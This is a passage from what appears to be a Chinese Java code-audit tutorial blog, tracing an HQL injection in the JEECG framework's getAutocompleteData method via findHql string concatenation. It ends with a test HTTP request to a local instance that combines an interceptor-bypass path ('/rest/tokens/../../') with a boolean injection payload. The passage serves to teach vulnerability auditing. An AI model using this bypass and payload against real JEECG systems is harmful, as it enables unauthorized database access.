+<figure class="code-block" data-lang="text"><figcaption><span class="code-lang">text</span><button class="code-copy" type="button" aria-label="复制代码">复制</button></figcaption><pre><code class="language-text">如果不懂@Service注解作用的话,可以通过下面的文章进行学习
+文章路径: Java Web基础-&gt;Spring-&gt;Spring 基于注解的配置,里面的“用于创建对象的注解标签-用法与例子”章节
+访问链接: https://www.yuque.com/pmiaowu/gpy1q8/ibw19z</code></pre></figure>
+<p><img src="https://cdn.nlark.com/yuque/0/2023/png/297422/1679283744437-be60473d-c347-48a1-bf82-d7f1032d4e75.png" alt="" loading="lazy" decoding="async" referrerpolicy="no-referrer"></p>
+<figure class="code-block" data-lang="text"><figcaption><span class="code-lang">text</span><button class="code-copy" type="button" aria-label="复制代码">复制</button></figcaption><pre><code class="language-text">搜索: systemService
+可以看到一共超过一百处匹配,涉及九个文件
+查看到有Controller使用systemService,那就没必要在继续向上追踪了
+这里就跟进JeecgFormDemoController.java</code></pre></figure>
+<p><img src="https://cdn.nlark.com/yuque/0/2023/png/297422/1679287052827-031a0b95-ed4e-4d56-b443-78d697167ae5.png" alt="" loading="lazy" decoding="async" referrerpolicy="no-referrer"></p>
+<figure class="code-block" data-lang="text"><figcaption><span class="code-lang">text</span><button class="code-copy" type="button" aria-label="复制代码">复制</button></figcaption><pre><code class="language-text">文件路径: ./jeecg/src/main/java/com/jeecg/demo/controller/JeecgFormDemoController.java
+问题方法: getAutocompleteData
+问题代码: systemService.findHql
+可以看得出来,并无过滤,并且字符串拼接并且外部可控,所以有注入</code></pre></figure>
+<p><img src="https://cdn.nlark.com/yuque/0/2023/png/297422/1679288224352-67e1fe95-f384-4c45-ae86-3d38cd3dbddf.png" alt="" loading="lazy" decoding="async" referrerpolicy="no-referrer"></p>
+<h3 id="0x0463-漏洞挖掘思路二">0x04.6.3 漏洞挖掘思路二<a class="anchor" href="#0x0463-漏洞挖掘思路二" aria-hidden="true">#</a></h3>
+<figure class="code-block" data-lang="text"><figcaption><span class="code-lang">text</span><button class="code-copy" type="button" aria-label="复制代码">复制</button></figcaption><pre><code class="language-text">搜索: org.hibernate.Session;
+可以看到一共有六处匹配,涉及六个文件
+跟进GenericBaseCommonDao.java</code></pre></figure>
+<p><img src="https://cdn.nlark.com/yuque/0/2023/png/297422/1679281418375-2836cbc6-8f90-4d1b-95de-196221d1266a.png" alt="" loading="lazy" decoding="async" referrerpolicy="no-referrer"></p>
+<figure class="code-block" data-lang="text"><figcaption><span class="code-lang">text</span><button class="code-copy" type="button" aria-label="复制代码">复制</button></figcaption><pre><code class="language-text">文件路径: ./jeecg/src/main/java/org/jeecgframework/core/common/dao/impl/GenericBaseCommonDao.java
+问题方法: findHql
+通过查看这个方法的代码,发现它调用了createQuery(...)
+而这个createQuery(...)方法,如果是字符串拼接并且外部可控的话,那么就会产生SQL注入漏洞</code></pre></figure>
+<p><img src="https://cdn.nlark.com/yuque/0/2023/png/297422/1679279439899-5c7c0755-3346-4ba4-91f6-0f00f86727e3.png" alt="" loading="lazy" decoding="async" referrerpolicy="no-referrer"></p>
+<figure class="code-block" data-lang="text"><figcaption><span class="code-lang">text</span><button class="code-copy" type="button" aria-label="复制代码">复制</button></figcaption><pre><code class="language-text">全局搜索一下findHql()方法,只要是字符串拼接并且外部可控就可能有注入
+搜索: .findHql(
+可以看到一共超过一百处匹配,涉及三十一个文件
+这里就只分析JeecgFormDemoController.java这个文件了</code></pre></figure>
+<p><img src="https://cdn.nlark.com/yuque/0/2023/png/297422/1679293359758-4fbbfceb-887c-41e5-86ea-91c0a672e7b7.png" alt="" loading="lazy" decoding="async" referrerpolicy="no-referrer"></p>
+<figure class="code-block" data-lang="text"><figcaption><span class="code-lang">text</span><button class="code-copy" type="button" aria-label="复制代码">复制</button></figcaption><pre><code class="language-text">文件路径: ./jeecg/src/main/java/com/jeecg/demo/controller/JeecgFormDemoController.java
+问题方法: getAutocompleteData
+问题代码: systemService.findHql
+可以通过下面简单的流程跟踪中看得出来,并无过滤,并且字符串拼接并且外部可控,所以有注入</code></pre></figure>
+<p><img src="https://cdn.nlark.com/yuque/0/2023/png/297422/1679293875001-f2ad71b8-3aa4-4cb3-9a3c-07e2366c23b4.png" alt="" loading="lazy" decoding="async" referrerpolicy="no-referrer"><img src="https://cdn.nlark.com/yuque/0/2023/png/297422/1679293776164-a8bbc3a4-6652-4f83-b79b-6d909e4043e0.png" alt="" loading="lazy" decoding="async" referrerpolicy="no-referrer"><img src="https://cdn.nlark.com/yuque/0/2023/png/297422/1679293956060-83eca7b8-4d6f-42eb-8f70-9aa65b1f767e.png" alt="" loading="lazy" decoding="async" referrerpolicy="no-referrer"><img src="https://cdn.nlark.com/yuque/0/2023/png/297422/1679294000871-5ec50789-aedc-4abd-9f8c-fedbb5ee4771.png" alt="" loading="lazy" decoding="async" referrerpolicy="no-referrer"><img src="https://cdn.nlark.com/yuque/0/2023/png/297422/1679294056864-2a32a252-0457-4334-86d3-2805bc790455.png" alt="" loading="lazy" decoding="async" referrerpolicy="no-referrer"></p>
+<h3 id="0x0464-漏洞测试">0x04.6.4 漏洞测试<a class="anchor" href="#0x0464-漏洞测试" aria-hidden="true">#</a></h3>
+<figure class="code-block" data-lang="text"><figcaption><span class="code-lang">text</span><button class="code-copy" type="button" aria-label="复制代码">复制</button></figcaption><pre><code class="language-text">漏洞数据包:
+POST /jeecg_war/rest/tokens/../../jeecgFormDemoController.do?getAutocompleteData HTTP/1.1
+Host: 127.0.0.1:8088
+Accept-Encoding: gzip, deflate
+Accept-Language: zh-CN,zh;q=0.9,en;q=0.8
+Connection: close
+Content-Type: application/x-www-form-urlencoded
+Content-Length: 2
+
+q=&#x27;and &#x27;1&#x27;like&#x27;1</code></pre></figure>
+<p><img src="https://cdn.nlark.com/yuque/0/2023/png/297422/1679294230583-3e32fc15-8e8d-4ce8-a6a8-fe9b69d16cb3.png" alt="" loading="lazy" decoding="async" referrerpolicy="no-referrer"><img src="https://cdn.nlark.com/yuque/0/2023/png/297422/1679294269562-46e2aa2f-bd28-4d7f-a7c3-5a6a51e2ec2d.png" alt="" loading="lazy" decoding="async" referrerpolicy="no-referrer"><img src="https://cdn.nlark.com/yuque/0/2023/png/297422/1679294293586-bfa71bcd-9d92-46ad-bb0b-d8a39ba845e0.png" alt="" loading="lazy" decoding="async" referrerpolicy="no-referrer"><img src="https://cdn.nlark.com/yuque/0/2023/png/297422/1679294349108-878c6b8f-24f6-4f65-b08a-8bbbc5837a61.png" alt="" loading="lazy" decoding="async" referrerpolicy="no-referrer"><img src="https://cdn.nlark.com/yuque/0/2023/png/297422/1679294366172-c3d72c41-689f-4691-b3cd-53561132fa53.png" alt="" loading="lazy" decoding="async" referrerpolicy="no-referrer"></p>
+<h1 id="0x05-小结">0x05 小结<a class="anchor" href="#0x05-小结" aria-hidden="true">#</a></h1>
+<figure class="code-block" data-lang="text"><figcaption><span class="code-lang">text</span><button class="code-copy" type="button" aria-label="复制代码">复制</button></figcaption><pre><code class="language-text">这个JEECG漏洞很多,我这里就只列出我感觉比较有学习意义的漏洞出来
+读者们如果跟着复现并理解了的话,那么基本上Java代码审计就算是入门了
+希望读者们可以举一反三,以后审计其它源码的时候,根据这套源码的挖掘思路,挖掘出更多的漏洞</code></pre></figure>
+  </div>
+  <div class="pager"><a class="pager-item prev" href="cfet4g96poi3on47.html"><span>← 更新一篇</span><b>Log4j2复现</b></a><a class="pager-item next" href="wc6lggzgxg04vu6v.html"><span>更早一篇 →</span><b>总结</b></a></div>
+</article>
+<aside class="toc-wrap"><div class="toc" id="toc"><p class="toc-title">本页目录</p><ul><li class="toc-l2"><a href="#0x021-概述">0x02.1 概述</a></li><li class="toc-l2"><a href="#0x022-通读webxml">0x02.2 通读web.xml</a></li><li class="toc-l2"><a href="#0x023-通读spring-mvcxml">0x02.3 通读spring-mvc.xml</a></li><li class="toc-l3"><a href="#0x0231-概述">0x02.3.1 概述</a></li><li class="toc-l3"><a href="#0x0232-拦截器绕过过程">0x02.3.2 拦截器绕过过程</a></li><li class="toc-l3"><a href="#0x0233-拦截器绕过测试">0x02.3.3 拦截器绕过测试</a></li><li class="toc-l2"><a href="#0x031-概述">0x03.1 概述</a></li><li class="toc-l2"><a href="#0x032-审计策略">0x03.2 审计策略</a></li><li class="toc-l2"><a href="#0x033-druid未授权访问">0x03.3 Druid未授权访问</a></li><li class="toc-l3"><a href="#0x0331-漏洞挖掘">0x03.3.1 漏洞挖掘</a></li><li class="toc-l3"><a href="#0x0332-漏洞测试">0x03.3.2 漏洞测试</a></li><li class="toc-l2"><a href="#0x034-fastjson反序列化">0x03.4 FastJson反序列化</a></li><li class="toc-l3"><a href="#0x0341-漏洞挖掘">0x03.4.1 漏洞挖掘</a></li><li class="toc-l3"><a href="#0x0342-漏洞测试">0x03.4.2 漏洞测试</a></li><li class="toc-l2"><a href="#0x041-概述">0x04.1 概述</a></li><li class="toc-l2"><a href="#0x042-注意项">0x04.2 注意项</a></li><li class="toc-l2"><a href="#0x043-任意文件下载jar包里的">0x04.3 任意文件下载(jar包里的)</a></li><li class="toc-l3"><a href="#0x0431-漏洞挖掘">0x04.3.1 漏洞挖掘</a></li><li class="toc-l3"><a href="#0x0432-漏洞测试">0x04.3.2 漏洞测试</a></li><li class="toc-l2"><a href="#0x044-任意文件上传源码里的">0x04.4 任意文件上传(源码里的)</a></li><li class="toc-l3"><a href="#0x0441-漏洞挖掘">0x04.4.1 漏洞挖掘</a></li><li class="toc-l3"><a href="#0x0442-漏洞测试">0x04.4.2 漏洞测试</a></li><li class="toc-l2"><a href="#0x045-zip解压问题源码里的">0x04.5 Zip解压问题(源码里的)</a></li><li class="toc-l3"><a href="#0x0451-漏洞挖掘">0x04.5.1 漏洞挖掘</a></li><li class="toc-l3"><a href="#0x0452-恶意压缩包制作">0x04.5.2 恶意压缩包制作</a></li><li class="toc-l3"><a href="#0x0453-漏洞测试">0x04.5.3 漏洞测试</a></li><li class="toc-l2"><a href="#0x046-sql注入-hibernate-hql">0x04.6 SQL注入-Hibernate-HQL</a></li><li class="toc-l3"><a href="#0x0461-概述">0x04.6.1 概述</a></li><li class="toc-l3"><a href="#0x0462-漏洞挖掘思路一">0x04.6.2 漏洞挖掘思路一</a></li><li class="toc-l3"><a href="#0x0463-漏洞挖掘思路二">0x04.6.3 漏洞挖掘思路二</a></li><li class="toc-l3"><a href="#0x0464-漏洞测试">0x04.6.4 漏洞测试</a></li></ul><a class="toc-top" href="#top">↑ 回到顶部</a></div></aside>
+</main>
+<footer class="footer">
+  <div class="footer-wave" aria-hidden="true">
+    <svg viewBox="0 0 1440 60" preserveAspectRatio="none"><path d="M0,32 C240,4 420,56 700,34 C960,14 1180,54 1440,26 L1440,60 L0,60 Z"/></svg>
+  </div>
+  <div class="footer-inner">
+    <div class="footer-brand">
+      <span class="brand-mark"><svg viewBox="0 0 32 32" width="26" height="26" aria-hidden="true"><defs><linearGradient id="lg" x1="0" y1="0" x2="1" y2="1"><stop offset="0" stop-color="#3aa9f0"/><stop offset="1" stop-color="#ff7fb0"/></linearGradient></defs><path d="M9.2 14 7.4 7.2l6.4 3.6zM22.8 14l1.8-6.8-6.4 3.6z" fill="url(#lg)"/><path d="M16 10.6c-4.8 0-7.9 3.2-7.9 7.3 0 4 3.5 6.7 7.9 6.7s7.9-2.7 7.9-6.7c0-4.1-3.1-7.3-7.9-7.3z" fill="url(#lg)"/><circle cx="13.1" cy="17.6" r="2.2" fill="#fff"/><circle cx="18.9" cy="17.6" r="2.2" fill="#fff"/><circle cx="13.1" cy="18.1" r="1.1" fill="#161d33"/><circle cx="18.9" cy="18.1" r="1.1" fill="#161d33"/><path d="M16 20.6l.9 1.1-.9 1.1-.9-1.1z" fill="#fff"/></svg></span>
+      <div><b>月笔记</b><p>moon 的 Java 安全学习笔记：反序列化、利用链、代码审计、内存马、RASP 与 Web 安全实战。</p></div>
+    </div>
+    <div class="footer-links">
+      <a href="../notes/index.html">全部笔记</a>
+      <a href="../about.html">关于本站</a>
+      <a href="https://www.yuque.com/jiangyueshi-xoot8/eptvim" target="_blank" rel="noopener noreferrer">语雀原站 ↗</a>
+      <a href="../feed.xml">RSS</a>
+    </div>
+    <p class="footer-meta">© 2026 moon · 由 <code>build.py</code> 生成 · 笔记同步自语雀</p>
+  </div>
+  <div class="footer-cat" aria-hidden="true">
+  <svg viewBox="0 0 132 104">
+    <defs>
+      <linearGradient id="fcf" x1="0" y1="0" x2="0.8" y2="1">
+        <stop offset="0" stop-color="#2b3155"/><stop offset="1" stop-color="#12162c"/>
+      </linearGradient>
+    </defs>
+    <path d="M36 46 27 14l26 12z" fill="url(#fcf)"/>
+    <path d="M96 46 105 14 79 26z" fill="url(#fcf)"/>
+    <path d="M38 43 33 22l18 9z" fill="#ff9cc0"/>
+    <path d="M94 43 99 22 81 31z" fill="#ff9cc0"/>
+    <path d="M66 26c-24 0-41 17-41 38 0 21 18 34 41 34s41-13 41-34c0-21-17-38-41-38z" fill="url(#fcf)"/>
+    <g class="fc-eyes">
+      <ellipse cx="49" cy="60" rx="10.5" ry="11.5" fill="#fff"/>
+      <ellipse cx="83" cy="60" rx="10.5" ry="11.5" fill="#fff"/>
+      <ellipse cx="49" cy="62" rx="6.4" ry="7.4" fill="#1b2038"/>
+      <ellipse cx="83" cy="62" rx="6.4" ry="7.4" fill="#1b2038"/>
+      <circle cx="51.6" cy="57.4" r="2.3" fill="#dff4ff"/>
+      <circle cx="85.6" cy="57.4" r="2.3" fill="#dff4ff"/>
+    </g>
+    <circle cx="31" cy="76" r="6" fill="#ff8fc0" opacity=".45"/>
+    <circle cx="101" cy="76" r="6" fill="#ff8fc0" opacity=".45"/>
+    <path d="M66 74l4.2 3.6-4.2 3.6-4.2-3.6z" fill="#ff7fb0"/>
+    <path d="M28 68H16M30 76l-11 3M104 68h12M102 76l11 3" fill="none" stroke="#4a5074" stroke-width="2" stroke-linecap="round"/>
+    <ellipse cx="50" cy="97" rx="12" ry="6" fill="#1a1f39"/>
+    <ellipse cx="82" cy="97" rx="12" ry="6" fill="#1a1f39"/>
+  </svg>
+</div>
+</footer>
+<button class="to-top" id="toTop" type="button" aria-label="回到顶部">↑</button>
+<div class="search-modal" id="searchModal" hidden>
+  <div class="sm-backdrop" data-search-close></div>
+  <div class="sm-panel" role="dialog" aria-modal="true" aria-label="站内搜索">
+    <div class="sm-input-row">
+      <span class="sm-icon"><svg viewBox="0 0 24 24" width="18" height="18" fill="none" stroke="currentColor" stroke-width="1.8" stroke-linecap="round"><circle cx="11" cy="11" r="6.5"/><path d="M16 16l4 4"/></svg></span>
+      <input id="searchInput" type="text" placeholder="搜索标题、分类或正文…" autocomplete="off" spellcheck="false">
+      <kbd>Esc</kbd>
+    </div>
+    <div class="sm-results" id="searchResults"></div>
+    <div class="sm-foot"><span><kbd>↑</kbd><kbd>↓</kbd> 选择</span><span><kbd>Enter</kbd> 打开</span><span id="searchHint">全文检索</span></div>
+  </div>
+</div>
+<script src="../assets/app.js" defer></script>
+</body>
+</html>
